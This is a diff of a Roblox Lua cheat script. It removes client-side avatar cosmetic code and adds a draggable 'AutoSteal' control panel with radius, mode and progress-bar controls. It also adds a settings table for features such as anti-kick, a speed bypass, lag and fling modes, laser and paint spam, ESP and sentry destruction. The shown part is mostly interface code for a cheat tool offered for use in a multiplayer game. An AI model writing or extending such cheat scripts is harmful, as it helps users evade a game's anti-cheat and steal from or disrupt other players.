+	radiusLbl.TextSize = 11
+	radiusLbl.TextXAlignment = Enum.TextXAlignment.Right
+	radiusLbl.ZIndex = 62
 
-    if LP.Character then captureOriginal(LP.Character) end
-    hubConnect(LP.CharacterAdded, function(character)
-        packageActive = false
-        scaleToken = scaleToken + 1
-        character:WaitForChild("Humanoid", 5)
-        captureOriginal(character)
-        if _G._VlonEBodyType ~= "OFF" then
-            task.wait(0.5)
-            pcall(setVlonEBodyType, _G._VlonEBodyType)
-        end
-    end)
+	local barBg = Instance.new("Frame", body)
+	barBg.Size = UDim2.new(1, 0, 0, 14)
+	barBg.Position = UDim2.fromOffset(0, 26)
+	barBg.BackgroundColor3 = COL.barBg
+	barBg.BorderSizePixel = 0
+	barBg.ZIndex = 62
+	corner(barBg, 6)
+	local barFill = Instance.new("Frame", barBg)
+	barFill.Size = UDim2.new(0, 0, 1, 0)
+	barFill.BackgroundColor3 = Color3.fromRGB(100, 255, 160)
+	barFill.BorderSizePixel = 0
+	barFill.ZIndex = 63
+	corner(barFill, 6)
+	local barGrad = Instance.new("UIGradient", barFill)
+	barGrad.Color = ColorSequence.new({
+ ColorSequenceKeypoint.new(0, Color3.fromRGB(80, 220, 140)),
+ ColorSequenceKeypoint.new(1, Color3.fromRGB(180, 255, 210)),
+	})
 
-    task.spawn(function()
-        task.wait(1.1)
-        if _G._VlonEBodyType and _G._VlonEBodyType ~= "OFF" then
-            pcall(setVlonEBodyType, _G._VlonEBodyType)
-        end
-    end)
-end)()
+	local expandPanel = Instance.new("Frame", main)
+	expandPanel.Size = UDim2.new(1, -16, 0, 130)
+	expandPanel.Position = UDim2.fromOffset(8, 78)
+	expandPanel.BackgroundTransparency = 1
+	expandPanel.ZIndex = 61
+	expandPanel.Visible = saved.expanded == true
 
-local vloneDescriptionPropertyByAssetType = {
-    [8] = "HatAccessory", [41] = "HairAccessory", [42] = "FaceAccessory",
-    [43] = "NeckAccessory", [44] = "ShouldersAccessory", [45] = "FrontAccessory",
-    [46] = "BackAccessory", [47] = "WaistAccessory", [64] = "TShirtAccessory",
-    [65] = "ShirtAccessory", [66] = "PantsAccessory", [67] = "JacketAccessory",
-    [68] = "SweaterAccessory", [69] = "ShortsAccessory", [70] = "LeftShoeAccessory",
-    [71] = "RightShoeAccessory", [72] = "DressSkirtAccessory",
-}
+	local radTitle = Instance.new("TextLabel", expandPanel)
+	radTitle.Size = UDim2.new(1,0,0,14)
+	radTitle.BackgroundTransparency = 1
+	radTitle.Text = "Radius (studs)"
+	radTitle.TextColor3 = COL.white
+	radTitle.Font = Enum.Font.GothamBold
+	radTitle.TextSize = 10
+	radTitle.TextXAlignment = Enum.TextXAlignment.Left
+	radTitle.ZIndex = 62
 
-local function attachVlonEAccessory(character, humanoid, accessory)
-    if not accessory or not accessory:IsA("Accessory") then return false end
-    markVlonESkin(accessory)
-    pcall(function() humanoid:AddAccessory(accessory) end)
-    if accessory.Parent ~= character then accessory.Parent = character end
+	local radBox = Instance.new("TextBox", expandPanel)
+	radBox.Size = UDim2.new(0, 70, 0, 24)
+	radBox.Position = UDim2.fromOffset(0, 18)
+	radBox.BackgroundColor3 = COL.row
+	radBox.BorderSizePixel = 0
+	radBox.Text = tostring(math.floor(autoStealRadius))
+	radBox.TextColor3 = COL.white
+	radBox.Font = Enum.Font.GothamBold
+	radBox.TextSize = 12
+	radBox.ClearTextOnFocus = false
+	radBox.ZIndex = 63
+	corner(radBox, 6)
 
-    local handle = accessory:FindFirstChild("Handle")
-    if not handle or not handle:IsA("BasePart") then return accessory.Parent == character end
-    if handle:FindFirstChild("AccessoryWeld") then return true end
-    local handleAttachment = handle:FindFirstChildWhichIsA("Attachment")
-    if not handleAttachment then return accessory.Parent == character end
-    local bodyAttachment
-    for _, object in ipairs(character:GetDescendants()) do
-        if object:IsA("Attachment") and object.Name == handleAttachment.Name
-            and not object:IsDescendantOf(accessory) then
-            bodyAttachment = object
-            break
-        end
-    end
-    local bodyPart = bodyAttachment and bodyAttachment.Parent
-    if bodyPart and bodyPart:IsA("BasePart") then
-        handle.Anchored = false
-        handle.CanCollide = false
-        handle.CanTouch = false
-        handle.CanQuery = false
-        handle.Massless = true
-        handle.CFrame = bodyPart.CFrame * bodyAttachment.CFrame * handleAttachment.CFrame:Inverse()
-        local weld = Instance.new("WeldConstraint")
-        weld.Name = "VlonEAccessoryWeld"
-        weld.Part0, weld.Part1, weld.Parent = bodyPart, handle, handle
-    end
-    return true
-end
+	local radMinus = Instance.new("TextButton", expandPanel)
+	radMinus.Size = UDim2.fromOffset(28, 24)
+	radMinus.Position = UDim2.fromOffset(78, 18)
+	radMinus.BackgroundColor3 = COL.row
+	radMinus.Text = "−"
+	radMinus.TextColor3 = COL.white
+	radMinus.Font = Enum.Font.GothamBold
+	radMinus.TextSize = 14
+	radMinus.ZIndex = 63
+	corner(radMinus, 6)
 
-local function ensureVlonEHats(character, humanoid)
-    local skin = getVlonESkin()
-    local description = Instance.new("HumanoidDescription")
-    description.HatAccessory = skin.hats or ""
-    local rig
-    local ok = pcall(function()
-        rig = Players:CreateHumanoidModelFromDescription(description, Enum.HumanoidRigType.R15)
-    end)
-    if not ok or not rig then
-        pcall(function()
-            rig = Players:CreateHumanoidModelFromDescriptionAsync(description, Enum.HumanoidRigType.R15)
-        end)
-    end
-    description:Destroy()
-    if not rig then return false end
-    local added = false
-    for _, sourceAccessory in ipairs(rig:GetChildren()) do
-        if sourceAccessory:IsA("Accessory") then
-            local duplicate = character:FindFirstChild(sourceAccessory.Name)
-            if not duplicate then
-                local clone = sourceAccessory:Clone()
-                if attachVlonEAccessory(character, humanoid, clone) then added = true end
-            end
-        end
-    end
-    rig:Destroy()
-    return added
-end
+	local radPlus = Instance.new("TextButton", expandPanel)
+	radPlus.Size = UDim2.fromOffset(28, 24)
+	radPlus.Position = UDim2.fromOffset(110, 18)
+	radPlus.BackgroundColor3 = COL.row
+	radPlus.Text = "+"
+	radPlus.TextColor3 = COL.white
+	radPlus.Font = Enum.Font.GothamBold
+	radPlus.TextSize = 14
+	radPlus.ZIndex = 63
+	corner(radPlus, 6)
 
-local function addVlonEAssetToDescription(description, assetId)
-    local ok, info = pcall(function()
-        return game:GetService("MarketplaceService"):GetProductInfo(assetId, Enum.InfoType.Asset)
-    end)
-    if not ok or not info then return false end
-    local assetType = tonumber(info.AssetTypeId)
-    if assetType == 11 then
-        description.Shirt = assetId
-        return true
-    elseif assetType == 12 then
-        description.Pants = assetId
-        return true
-    elseif assetType == 2 then
-        description.GraphicTShirt = assetId
-        return true
-    end
-    local property = vloneDescriptionPropertyByAssetType[assetType]
-    if not property then return false end
-    local current = ""
-    pcall(function() current = tostring(description[property] or "") end)
-    pcall(function()
-        description[property] = current == "" and tostring(assetId) or (current .. "," .. tostring(assetId))
-    end)
-    return true
-end
+	local bgTitle = Instance.new("TextLabel", expandPanel)
+	bgTitle.Size = UDim2.new(1,0,0,14)
+	bgTitle.Position = UDim2.fromOffset(0, 48)
+	bgTitle.BackgroundTransparency = 1
+	bgTitle.Text = "Background #1/" .. tostring(#BackgroundIDs)
+	bgTitle.TextColor3 = COL.white
+	bgTitle.Font = Enum.Font.GothamBold
+	bgTitle.TextSize = 10
+	bgTitle.TextXAlignment = Enum.TextXAlignment.Left
+	bgTitle.ZIndex = 62
 
-;(function()
-    local function idInList(list, id)
-        for entry in tostring(list or ""):gmatch("%d+") do
-            if tonumber(entry) == id then return true end
-        end
-        return false
-    end
-    local PREVIEW_CLEAR = {
-        "HatAccessory", "HairAccessory", "FaceAccessory", "NeckAccessory",
-        "ShouldersAccessory", "FrontAccessory", "BackAccessory", "WaistAccessory",
-        "ShirtAccessory", "PantsAccessory", "JacketAccessory", "SweaterAccessory",
-        "ShortsAccessory", "TShirtAccessory", "DressSkirtAccessory",
-    }
+	local bgPrev = Instance.new("TextButton", expandPanel)
+	bgPrev.Size = UDim2.fromOffset(40, 24)
+	bgPrev.Position = UDim2.fromOffset(0, 66)
+	bgPrev.BackgroundColor3 = COL.row
+	bgPrev.Text = "◀"
+	bgPrev.TextColor3 = COL.white
+	bgPrev.Font = Enum.Font.GothamBold
+	bgPrev.TextSize = 12
+	bgPrev.ZIndex = 63
+	corner(bgPrev, 6)
 
-    _G._KawatanBuildSetDescription = function(setName)
-        local skin = VLONE_SKINS[setName]
-        if not skin then return nil end
+	local bgNext = Instance.new("TextButton", expandPanel)
+	bgNext.Size = UDim2.fromOffset(40, 24)
+	bgNext.Position = UDim2.fromOffset(46, 66)
+	bgNext.BackgroundColor3 = COL.row
+	bgNext.Text = "▶"
+	bgNext.TextColor3 = COL.white
+	bgNext.Font = Enum.Font.GothamBold
+	bgNext.TextSize = 12
+	bgNext.ZIndex = 63
+	corner(bgNext, 6)
 
-        local base
-        pcall(function()
-            local humanoid = LP.Character and LP.Character:FindFirstChildOfClass("Humanoid")
-            if humanoid then base = humanoid:GetAppliedDescription() end
-        end)
-        if not base then
-            pcall(function() base = Players:GetHumanoidDescriptionFromUserId(LP.UserId) end)
-        end
+	local scaleTitle = Instance.new("TextLabel", expandPanel)
+	scaleTitle.Size = UDim2.new(0, 80, 0, 14)
+	scaleTitle.Position = UDim2.fromOffset(100, 50)
+	scaleTitle.BackgroundTransparency = 1
+	scaleTitle.Text = "Size GUI"
+	scaleTitle.TextColor3 = COL.dim
+	scaleTitle.Font = Enum.Font.GothamBold
+	scaleTitle.TextSize = 10
+	scaleTitle.TextXAlignment = Enum.TextXAlignment.Left
+	scaleTitle.ZIndex = 62
 
-        local description = base and base:Clone() or Instance.new("HumanoidDescription")
-        if not base then
-            local tone = Color3.fromRGB(204, 142, 105)
-            for _, property in ipairs({"HeadColor", "TorsoColor", "LeftArmColor",
-                "RightArmColor", "LeftLegColor", "RightLegColor"}) do
-                pcall(function() description[property] = tone end)
-            end
-        end
-        for _, property in ipairs(PREVIEW_CLEAR) do
-            pcall(function() description[property] = "" end)
-        end
-        pcall(function() description.Shirt = 0 end)
-        pcall(function() description.Pants = 0 end)
-        pcall(function() description.GraphicTShirt = 0 end)
-        pcall(function()
-            description.HatAccessory = skin.hats or ""
-            description.HairAccessory = skin.hair or ""
-        end)
-        for _, assetId in ipairs(skin.accessories or {}) do
-            if not idInList(skin.hats, assetId) and not idInList(skin.hair, assetId) then
-                pcall(addVlonEAssetToDescription, description, assetId)
-            end
-        end
-        for _, assetId in ipairs(skin.clothing or {}) do
-            pcall(addVlonEAssetToDescription, description, assetId)
-        end
-        return description
-    end
-end)()
+	local scaleMinus = Instance.new("TextButton", expandPanel)
+	scaleMinus.Size = UDim2.fromOffset(36, 24)
+	scaleMinus.Position = UDim2.fromOffset(100, 66)
+	scaleMinus.BackgroundColor3 = COL.row
+	scaleMinus.Text = "−"
+	scaleMinus.TextColor3 = COL.white
+	scaleMinus.Font = Enum.Font.GothamBold
+	scaleMinus.TextSize = 16
+	scaleMinus.ZIndex = 63
+	corner(scaleMinus, 6)
 
-local function addVlonEAsset(character, humanoid, assetId)
-    for _, existing in ipairs(character:GetChildren()) do
-        if existing:IsA("Accessory") then
-            local sameAsset = false
-            pcall(function() sameAsset = tonumber(existing.SourceAssetId) == tonumber(assetId) end)
-            if sameAsset then return true end
-        end
-    end
-    local ok, objects = pcall(function()
-        return game:GetObjects("rbxassetid://" .. tostring(assetId))
-    end)
-    if not ok or type(objects) ~= "table" or #objects == 0 then
-        local loaded
-        local insertOk = pcall(function()
-            loaded = game:GetService("InsertService"):LoadAsset(assetId)
-        end)
-        if insertOk and loaded then objects = {loaded} else return false end
-    end
-    local added = false
-    for _, rootObject in ipairs(objects) do
-        local candidates = {}
-        if rootObject:IsA("Accessory") or rootObject:IsA("Shirt")
-            or rootObject:IsA("Pants") or rootObject:IsA("ShirtGraphic") then
-            table.insert(candidates, rootObject)
-        else
-            for _, child in ipairs(rootObject:GetDescendants()) do
-                if child:IsA("Accessory") or child:IsA("Shirt")
-                    or child:IsA("Pants") or child:IsA("ShirtGraphic") then
-                    table.insert(candidates, child)
-                end
-            end
-        end
-        for _, candidate in ipairs(candidates) do
-            local clone = markVlonESkin(candidate:Clone())
-            if clone:IsA("Accessory") then
-                attachVlonEAccessory(character, humanoid, clone)
-            else
-                for _, existing in ipairs(character:GetChildren()) do
-                    if existing.ClassName == clone.ClassName then existing:Destroy() end
-                end
-                clone.Parent = character
-            end
-            added = true
-        end
-        pcall(function() rootObject:Destroy() end)
-    end
-    return added
-end
+	local scalePlus = Instance.new("TextButton", expandPanel)
+	scalePlus.Size = UDim2.fromOffset(36, 24)
+	scalePlus.Position = UDim2.fromOffset(142, 66)
+	scalePlus.BackgroundColor3 = COL.row
+	scalePlus.Text = "+"
+	scalePlus.TextColor3 = COL.white
+	scalePlus.Font = Enum.Font.GothamBold
+	scalePlus.TextSize = 16
+	scalePlus.ZIndex = 63
+	corner(scalePlus, 6)
 
-local function addVlonEBodyPart(character, property, assetId)
-    local ok, objects = pcall(function()
-        return game:GetObjects("rbxassetid://" .. tostring(assetId))
-    end)
-    if not ok or not objects or not objects[1] then return false end
-    local source = objects[1]
-    local container = markVlonESkin(Instance.new("Folder"))
-    container.Name = "VlonEBody_" .. property
-    container.Parent = character
-    local matched = false
-    local sourceParts = source:IsA("BasePart") and {source} or source:GetDescendants()
-    for _, part in ipairs(sourceParts) do
-        if part:IsA("BasePart") then
-            local target = character:FindFirstChild(part.Name)
-            if target and target:IsA("BasePart") and target.Name ~= "HumanoidRootPart" then
-                target.Transparency = 1
-                local clone = markVlonESkin(part:Clone())
-                clone.Anchored = false; clone.CanCollide = false; clone.CanTouch = false
-                clone.CanQuery = false; clone.Massless = true; clone.CFrame = target.CFrame
-                for _, joint in ipairs(clone:GetDescendants()) do
-                    if joint:IsA("JointInstance") or joint:IsA("Constraint") then joint:Destroy() end
-                end
-                clone.Parent = container
-                local weld = Instance.new("WeldConstraint")
-                weld.Part0, weld.Part1, weld.Parent = target, clone, clone
-                matched = true
-            end
-        end
-    end
-    pcall(function() source:Destroy() end)
-    if not matched then container:Destroy() end
-    return matched
-end
+	local scaleVal = Instance.new("TextLabel", expandPanel)
+	scaleVal.Size = UDim2.fromOffset(48, 24)
+	scaleVal.Position = UDim2.fromOffset(184, 66)
+	scaleVal.BackgroundTransparency = 1
+	scaleVal.Text = string.format("%.0f%%", (saved.scale or 1) * 100)
+	scaleVal.TextColor3 = COL.white
+	scaleVal.Font = Enum.Font.GothamBold
+	scaleVal.TextSize = 12
+	scaleVal.ZIndex = 62
 
-local function setVlonEHeadless(character, enabled)
-    local head = character and character:FindFirstChild("Head")
-    if not head then return end
-    local transparency = enabled and 1 or 0
-    head.Transparency = transparency
-    head.LocalTransparencyModifier = transparency
-    for _, object in ipairs(head:GetChildren()) do
-        if object:IsA("Decal") or object:IsA("Texture") or object:IsA("BasePart") then
-            object.Transparency = transparency
-            if object:IsA("BasePart") then object.LocalTransparencyModifier = transparency end
-        end
-    end
-end
-_G._KawatanSetHeadless = setVlonEHeadless
+	local function applyBg(idx)
+ saved.bgIndex = math.clamp(tonumber(idx) or 1, 1, #BackgroundIDs)
+ bgImg.Image = "rbxassetid://" .. BackgroundIDs[saved.bgIndex]
+ bgTitle.Text = "Background #" .. saved.bgIndex .. "/" .. #BackgroundIDs
+ saveVAS()
+	end
 
-local function applyVlonESkin(character)
-    local char = character or LP.Character
-    local humanoid = char and char:FindFirstChildOfClass("Humanoid")
-    if not humanoid then return false end
-    vloneSkinToken = vloneSkinToken + 1
-    local token = vloneSkinToken
-    restoreVlonEBodyTransparency(char)
-    clearVlonESkinObjects(char)
+	local function setRadius(v)
+ v = math.clamp(math.floor(tonumber(v) or 60), 1, 500)
+ autoStealRadius = v
+ _G.AceStealRadii = _G.AceStealRadii or {}
+ if selectedStealMode == "Normal" or selectedStealMode == "V1" then
+ _G.AceStealRadii.Normal = v
+ elseif selectedStealMode == "V3" then
+ _G.AceStealRadii.V3 = v
+ else
+ _G.AceStealRadii.Semi = v
+ end
+ if _G.AceNormalAutoStealSetRadius then pcall(_G.AceNormalAutoStealSetRadius, v) end
+ if _G.AceSemiSteal then _G.AceSemiSteal.radius = v end
+ radBox.Text = tostring(v)
+ radiusLbl.Text = "Radius: " .. tostring(v)
+ saveVAS()
+	end
 
-    local original
-    pcall(function() original = humanoid:GetAppliedDescription() end)
-    if original and not vloneOriginalDescriptions[char] then
-        vloneOriginalDescriptions[char] = original:Clone()
-    end
-    for _, object in ipairs(char:GetChildren()) do
-        if object:IsA("Accessory") or object:IsA("Accoutrement") then
-            pcall(function() object:Destroy() end)
-        end
-    end
-    if vloneAccessoryWatchers[char] then vloneAccessoryWatchers[char]:Disconnect() end
-    vloneAccessoryWatchers[char] = char.ChildAdded:Connect(function(object)
-        if not vloneSkinEnabled or not (object:IsA("Accessory") or object:IsA("Accoutrement")) then return end
-        task.defer(function()
-            if not object.Parent or object:GetAttribute("_VlonESkin") then return end
-            local sourceId = 0
-            pcall(function() sourceId = tonumber(object.SourceAssetId) or 0 end)
-            if not isVlonEAccessoryAllowed(sourceId) then
-                pcall(function() object:Destroy() end)
-            end
-        end)
-    end)
-    local appliedDescription
-    if original then
-        local skinDescription = original:Clone()
-        for _, property in ipairs({
-            "HatAccessory", "HairAccessory", "FaceAccessory", "NeckAccessory",
-            "ShouldersAccessory", "FrontAccessory", "BackAccessory", "WaistAccessory",
-            "ShirtAccessory", "PantsAccessory", "JacketAccessory", "SweaterAccessory",
-            "ShortsAccessory", "TShirtAccessory", "DressSkirtAccessory",
-        }) do
-            pcall(function() skinDescription[property] = "" end)
-        end
-        pcall(function() skinDescription.Shirt = 0 end)
-        pcall(function() skinDescription.Pants = 0 end)
-        pcall(function() skinDescription.GraphicTShirt = 0 end)
-        pcall(function()
-            skinDescription.HatAccessory = getVlonESkin().hats or ""
-            skinDescription.HairAccessory = getVlonESkin().hair or ""
-        end)
-        for _, assetId in ipairs(getVlonESkin().clothing) do
-            pcall(addVlonEAssetToDescription, skinDescription, assetId)
-        end
+	local function currentMode()
+ if selectedStealMode == "Semi" then
+ return (autoStealV2Version == "V2") and "V3" or "V2"
+ end
+ if selectedStealMode == "V3" then return "V3" end
+ return "V1"
+	end
 
-        pcall(function() humanoid:ApplyDescription(skinDescription) end)
-    end
+	local function applyMode(mode)
+ _G.AceStealRadii = _G.AceStealRadii or { Normal = 60, Semi = 9, V3 = 60 }
+ if mode == "V1" then
+ selectedStealMode = "Normal"
+ autoStealRadius = _G.AceStealRadii.Normal or 60
+ elseif mode == "V2" then
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V1"
+ autoStealRadius = _G.AceStealRadii.Semi or 9
+ else
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V2"
+ autoStealRadius = _G.AceStealRadii.Semi or _G.AceStealRadii.V3 or 9
+ end
+ setRadius(autoStealRadius)
+ if autoStealEnabled and _G.AceAutoStealSync then
+ pcall(_G.AceAutoStealSync)
+ end
+ saveVAS()
+	end
 
-    task.wait()
-    if not vloneSkinEnabled or token ~= vloneSkinToken or not char.Parent then return false end
-    pcall(function() appliedDescription = humanoid:GetAppliedDescription() end)
-    for _, assetId in ipairs(getVlonESkin().accessories) do addVlonEAsset(char, humanoid, assetId) end
-    pcall(ensureVlonEHats, char, humanoid)
-    for _, assetId in ipairs(getVlonESkin().clothing) do addVlonEAsset(char, humanoid, assetId) end
-    applyKawatanSkinColor(char)
-    task.delay(0.35, function() if char.Parent then applyKawatanSkinColor(char) end end)
-    setVlonEHeadless(char, getVlonESkin().headless ~= false
-        or _G._VlonEStandaloneHeadless == true)
-    local korbloxLegs = getVlonESkin().korblox or "Right"
-    if _G._KawatanKorbloxUserSet then
-        korbloxLegs = _G._RaVeKorbloxMode or korbloxLegs
-    end
-    _G._RaVeKorbloxMode = korbloxLegs
-    pcall(_G._RaVeApplyKorblox, korbloxLegs)
-    if _G._VlonEBodyType ~= "OFF" then task.defer(setVlonEBodyType, _G._VlonEBodyType) end
-    return true
-end
+	local function styleModes()
+ local cur = currentMode()
+ for n,b in pairs(modeBtns) do
+ local on = (n == cur)
+ b.BackgroundColor3 = on and Color3.fromRGB(240,240,245) or COL.row
+ b.TextColor3 = on and Color3.fromRGB(10,10,12) or COL.white
+ end
+	end
 
-local function clearVlonESkin(character)
-    vloneSkinToken = vloneSkinToken + 1
-    local char = character or LP.Character
-    if not char then return end
-    if vloneAccessoryWatchers[char] then
-        vloneAccessoryWatchers[char]:Disconnect()
-        vloneAccessoryWatchers[char] = nil
-    end
-    clearVlonESkinObjects(char)
-    restoreVlonEBodyTransparency(char)
-    pcall(_G._RaVeClearKorblox)
-    _G._RaVeKorbloxMode = vlonePreviousKorbloxMode or "Off"
-    local humanoid = char:FindFirstChildOfClass("Humanoid")
-    local original = vloneOriginalDescriptions[char]
-    if humanoid and original then
-        local restored = pcall(function() humanoid:ApplyDescriptionClientServer(original:Clone()) end)
-        if not restored then restored = pcall(function() humanoid:ApplyDescriptionReset(original:Clone()) end) end
-        if not restored then pcall(function() humanoid:ApplyDescription(original:Clone()) end) end
-    end
-    local keepHeadless = _G._VlonEStandaloneHeadless == true
-    setVlonEHeadless(char, keepHeadless)
-    if keepHeadless then task.delay(0.25, function() setVlonEHeadless(char, true) end) end
-    if _G._RaVeKorbloxMode ~= "Off" then
-        task.delay(0.2, function() pcall(_G._RaVeApplyKorblox, _G._RaVeKorbloxMode) end)
-    end
-end
+	local function refreshUI()
+ local on = autoStealEnabled == true
+ onBtn.Text = on and "ON" or "OFF"
+ onBtn.BackgroundColor3 = on and COL.greenBg or COL.off
+ onBtn.TextColor3 = on and COL.green or COL.white
+ radiusLbl.Text = "Radius: " .. tostring(math.floor(tonumber(autoStealRadius) or 60))
+ styleModes()
+	end
 
-setVlonESkinEnabled = function(on)
-    if on and not vloneSkinEnabled then
-        vlonePreviousKorbloxMode = _G._RaVeKorbloxMode or "Off"
-    end
-    vloneSkinEnabled = on and true or false
-    if vloneSkinEnabled then
-        task.spawn(applyVlonESkin, LP.Character)
-    else
-        clearVlonESkin(LP.Character)
-    end
-end
+	local function setStealOn(state)
+ autoStealEnabled = state and true or false
+ _G.autoStealEnabled = autoStealEnabled
+ -- ensure setups exist
+ pcall(function()
+ if _G.__AceSetupNormalAutoSteal then _G.__AceSetupNormalAutoSteal() end
+ end)
+ pcall(function()
+ if _G.__AceSetupSemiAutoSteal then _G.__AceSetupSemiAutoSteal() end
+ end)
+ if _G.AceAutoStealSync then
+ local ok, err = pcall(_G.AceAutoStealSync)
+ if not ok then warn("[AutoSteal] Sync error:", err) end
+ else
+ warn("[AutoSteal] AceAutoStealSync missing")
+ end
+ -- force start if still not
+ if autoStealEnabled then
+ local mode = selectedStealMode
+ if mode == "Normal" or mode == "V1" then
+ if _G.AceNormalAutoStealStart then pcall(_G.AceNormalAutoStealStart) end
+ elseif mode == "Semi" or mode == "V2" or mode == "V3" then
+ -- V3 UI = Semi Version2
+ if mode == "V3" then
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V2"
+ end
+ if _G.AceSemiAutoStealStart then pcall(_G.AceSemiAutoStealStart) end
+ end
+ end
+ refreshUI()
+ saveVAS()
+ print("[AutoSteal] ON=", autoStealEnabled, "mode=", selectedStealMode, "radius=", autoStealRadius)
+	end
 
-hubConnect(LP.CharacterAdded, function(character)
-    if not vloneSkinEnabled then return end
-    character:WaitForChild("Humanoid", 3)
-    if vloneSkinEnabled then task.spawn(applyVlonESkin, character) end
+	onBtn.MouseButton1Click:Connect(function() setStealOn(not autoStealEnabled) end)
+	for name,b in pairs(modeBtns) do
+ b.MouseButton1Click:Connect(function() applyMode(name); refreshUI() end)
+	end
+	expBtn.MouseButton1Click:Connect(function()
+ saved.expanded = not saved.expanded
+ expandPanel.Visible = saved.expanded
+ main.Size = UDim2.fromOffset(BASE_W, saved.expanded and BASE_H_EXP or BASE_H)
+ expBtn.Text = saved.expanded and "−" or "+"
+ saveVAS()
+	end)
+	lockBtn.MouseButton1Click:Connect(function()
+ saved.locked = not saved.locked
+ lockBtn.Text = saved.locked and "🔒" or "🔓"
+ saveVAS()
+	end)
+	radBox.FocusLost:Connect(function() setRadius(radBox.Text) end)
+	radMinus.MouseButton1Click:Connect(function() setRadius((tonumber(autoStealRadius) or 60) - 1) end)
+	radPlus.MouseButton1Click:Connect(function() setRadius((tonumber(autoStealRadius) or 60) + 1) end)
+	bgPrev.MouseButton1Click:Connect(function() applyBg(saved.bgIndex - 1) end)
+	bgNext.MouseButton1Click:Connect(function() applyBg(saved.bgIndex + 1) end)
+	scaleMinus.MouseButton1Click:Connect(function()
+ saved.scale = math.clamp((saved.scale or 1) - 0.1, 0.5, 2.5)
+ uiScale.Scale = saved.scale
+ scaleVal.Text = string.format("%.0f%%", saved.scale * 100)
+ saveVAS()
+	end)
+	scalePlus.MouseButton1Click:Connect(function()
+ saved.scale = math.clamp((saved.scale or 1) + 0.1, 0.5, 2.5)
+ uiScale.Scale = saved.scale
+ scaleVal.Text = string.format("%.0f%%", saved.scale * 100)
+ saveVAS()
+	end)
+
+	RunService.RenderStepped:Connect(function()
+ local p = math.clamp(tonumber(_G.AceStealBarProgress) or 0, 0, 1)
+ barFill.Size = UDim2.new(p, 0, 1, 0)
+ radiusLbl.Text = "Radius: " .. tostring(math.floor(tonumber(autoStealRadius) or 60))
+ local pct = math.floor(p * 100 + 0.5)
+ if p > 0.005 then
+ statusLbl.Text = string.format("%d%%", pct)
+ statusLbl.TextSize = 22
+ statusLbl.Font = Enum.Font.GothamBlack
+ if pct >= 100 then
+ statusLbl.TextColor3 = Color3.fromRGB(120, 255, 160)
+ elseif pct >= 75 then
+ statusLbl.TextColor3 = Color3.fromRGB(255, 230, 100)
+ else
+ statusLbl.TextColor3 = Color3.fromRGB(255, 255, 255)
+ end
+ statusLbl.TextStrokeTransparency = 0.15
+ else
+ statusLbl.Text = autoStealEnabled and "READY" or "IDLE"
+ statusLbl.TextSize = 16
+ statusLbl.Font = Enum.Font.GothamBold
+ statusLbl.TextColor3 = autoStealEnabled and Color3.fromRGB(140, 255, 180) or COL.dim
+ statusLbl.TextStrokeTransparency = 0.35
+ end
+	end)
+
+	do
+ local dragging, start, startPos = false, nil, nil
+ local function begin(input)
+ if saved.locked then return end
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ dragging = true; start = input.Position; startPos = main.Position
+ end
+ end
+ header.InputBegan:Connect(begin)
+ main.InputBegan:Connect(begin)
+ UserInputService.InputChanged:Connect(function(input)
+ if not dragging or saved.locked then return end
+ if input.UserInputType == Enum.UserInputType.MouseMovement or input.UserInputType == Enum.UserInputType.Touch then
+ local d = input.Position - start
+ main.Position = UDim2.new(startPos.X.Scale, startPos.X.Offset + d.X, startPos.Y.Scale, startPos.Y.Offset + d.Y)
+ end
+ end)
+ UserInputService.InputEnded:Connect(function(input)
+ if input.UserInputType == Enum.UserInputType.MouseButton1 or input.UserInputType == Enum.UserInputType.Touch then
+ if dragging then dragging = false; saveVAS() end
+ end
+ end)
+	end
+
+	-- Restore mode + ON/OFF đã lưu
+	pcall(function()
+ if saved.mode == "V2" then
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V1"
+ elseif saved.mode == "V3" then
+ selectedStealMode = "Semi"
+ autoStealV2Version = "V2"
+ else
+ selectedStealMode = "Normal"
+ end
+ setRadius(autoStealRadius)
+	end)
+	refreshUI()
+	applyBg(saved.bgIndex)
+	if saved.enabled then
+ task.defer(function()
+ pcall(function() setStealOn(true) end)
+ end)
+	end
+	print("[AutoSteal] GUI ready — mode=", saved.mode, "enabled=", saved.enabled, "scale=", saved.scale)
 end)
+]==])
+	end
+end)
+
+local St = {
+	antiGummy = true, antiRagdoll = false, antiPaint = true, antiBoogie = true,
+	toolAim = true, speedOn = true, infJump = true, bodyLock = false, bodyLockRange = 20,
+	activeMode = "Normal",
+	modes = {
+ Normal = { norm = 59, steal = 30, key = Enum.KeyCode.T },
+ Lagger = { norm = 18, steal = 24, key = Enum.KeyCode.Q },
+ Custom = { norm = 33, steal = 33, key = Enum.KeyCode.C },
+	},
+	dropMode = 2, -- 1 Stand/Fling, 2 Jump
+	instaMode = "V1",
+	mobileBtns = true, guiLock = false, -- default ON: Drop / Insta / TP buttons
+	showStealBtn = true, showLaggerPanel = false, showPingLaggerPanel = false, showSpeedBypassPanel = false, speedBypassLock = false, panelGuiScale = 0.7, panelGuiWidth = 1, laggerPanelLock = false, pingPanelLock = false, -- hiện nút Auto Steal ngoài (độc lập auto steal on/off)
+	btnShape = "Square", -- Round | Box | Square
+	btnScale = 0.75,
+	menuScale = 1.0,
+	btnSizes = { mode = 50, drop = 50, insta = 50, tp = 50, sentry = 50, steal = 50 },
+	keys = {
+ Drop = Enum.KeyCode.X,
+ TPDown = Enum.KeyCode.F,
+ InstaReset = Enum.KeyCode.Z,
+ DestroySentry = Enum.KeyCode.H,
+ AutoSteal = nil, -- nil = None (no key)
+	},
+	esp = false, tracer = false, antiLag = false,
+	antiKick = true, wallOpacity = 0.12, speedMethod = "Velocity",
+	destroySentry = false,
+	spamLaser = false, spamPaint = false,
+	counterLaser = false, counterBoogie = false, counterSwapBody = false,
+	equipOnDrop = false,
+}
+local ToggleRefs = {} -- để Reset All cập nhật UI
+
+local CFG = "ZenonetopAllgear.json"
+local _saveToken = 0
+function autoSaveDebounced()
+	_saveToken = _saveToken + 1
+	local t = _saveToken
+	task.delay(0.35, function()
+ if t == _saveToken then pcall(saveCfg) end
+	end)
+end
+function _serializeValue(v, depth)
+	depth = depth or 0
+	if depth > 6 then return nil end
+	local t = typeof(v)
+	if t == "number" or t == "string" or t == "boolean" then
+ return v
+	elseif t == "EnumItem" then
+ return v.Name
+	elseif t == "table" then
+ local out = {}
